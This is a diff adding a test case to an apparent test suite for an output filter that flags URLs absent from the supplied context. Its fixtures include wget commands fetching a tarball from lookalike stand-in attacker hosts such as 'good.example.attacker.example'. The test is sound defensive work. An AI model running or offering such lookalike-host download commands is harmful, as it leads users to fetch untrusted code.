@@ -246,3 +246,9 @@ def test_output_filter_still_blocks_a_changed_host_or_path_after_normalising():
         "$ wget http://downloads.sourceforge.net.attacker.example/project/ganglia/",
     ):
         assert "url-not-in-context" in filter_output(answer, _GANGLIA_CONTEXT).reasons, answer
+
+
+def test_output_filter_does_not_join_a_backslash_break_inside_the_host():
+    context = "$ wget http://good.example\\\n.attacker.example/x.tar.gz\n"
+    answer = "$ wget http://good.example.attacker.example/x.tar.gz"
+    assert "url-not-in-context" in filter_output(answer, context).reasons
